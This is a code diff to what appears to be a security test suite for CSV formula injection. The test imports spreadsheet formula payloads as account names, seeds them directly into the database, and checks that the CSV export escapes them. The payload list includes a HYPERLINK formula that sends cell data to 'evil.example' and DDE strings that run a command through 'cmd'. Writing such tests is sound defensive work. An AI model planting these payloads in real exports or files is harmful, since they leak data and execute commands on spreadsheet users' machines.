@@ -127,6 +127,8 @@ export async function phase3(base, dbPath, S) {
   const payloads = ["=HYPERLINK(\"http://evil.example/?x=\"&A1,\"Open\")", "+1+cmd|' /C calc'!A0", "-2+3+cmd|' /C calc'!A0", "@SUM(1+1)*cmd|' /C calc'!A0", "\t=1+1", "=1+1"];
   r = await A.action("importAccountsAction", [{ fileName: "formula.csv", blankClears: false, rows: payloads.map((p) => ({ name: p, metrics: { [M.adoption]: { v: 10 } } })) }]);
   t.finding("Formula", "import refuses or neutralises cells starting with = + - @ (stored as typed)", (r.result?.created ?? 0) === 0, `${r.result?.created} formula-looking account names imported verbatim`);
+  // names typed before the import check existed must still export safely: add them directly, as older data
+  { const d = rw(); for (const p of payloads) d.prepare("INSERT OR IGNORE INTO accounts (tenant_id, name) VALUES (?, ?)").run(X.tenantId, p); d.close(); }
   const csv = (await A.get("/api/digest/export?format=csv")).text;
   const live = payloads.filter((p) => csv.split(/\r?\n/).some((line) => line.split(",").some((cell) => cell.replace(/^"|"$/g, "").replace(/""/g, "\"") === p)));
   t.finding("Formula", "digest .csv export escapes formula cells (prefix with ')", live.length === 0, `${live.length} of ${payloads.length} payloads appear as live formulas in the CSV, e.g. ${JSON.stringify(live[0])}`);
